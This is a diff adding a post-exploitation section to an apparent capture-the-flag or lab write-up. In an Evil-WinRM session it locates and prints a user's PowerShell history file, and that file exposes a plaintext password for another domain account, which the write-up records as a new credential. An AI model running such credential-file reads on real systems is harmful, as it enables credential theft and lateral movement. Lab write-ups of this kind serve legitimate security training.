@@ -340,7 +340,52 @@ WINRM       10.0.0.6        5985   WS-IT            [-] Neo4J does not seem to b
 
 
 ## Post Exploitation 
+
+####  Two commands to get the history file
+
+```
+(Get-PSReadlineOption).HistorySavePath  
+C:\Users\m.white\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ServerRemoteHost_history.txt
+```
+
+```
+cd C:\Users\m.white\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine
+*Evil-WinRM* PS C:\Users\m.white\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine> dir
+
+
+    Directory: C:\Users\m.white\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         10/3/2026   4:06 PM            417 ConsoleHost_history.txt
+
+
+*Evil-WinRM* PS C:\Users\m.white\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine> type ConsoleHost_history.txt
+Get-Process
+Get-ChildItem C:\Shares
+cd C:\Shares\IT
+dir
+ipconfig /all
+Test-Connection DC01
+$cred = New-Object System.Management.Automation.PSCredential('ORION\m.reeves', (ConvertTo-SecureString 'Pa$$word!123' -AsPlainText -Force))
+Invoke-Command -ComputerName WS-IT -Credential $cred -ScriptBlock { whoami }
+net use Z: \\WS-IT\IT /user:ORION\m.reeves Pa$$word!123
+Get-EventLog -LogName System -Newest 10
+cls
+exit
+*Evil-WinRM* PS C:\Users\m.white\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine> 
+
+```
+
+#### obtain new credential
+
+```
+m.reeves Pa$$word!123
+```
 ## Privilege Escalation 
+
+
 
 ## Flags  
 
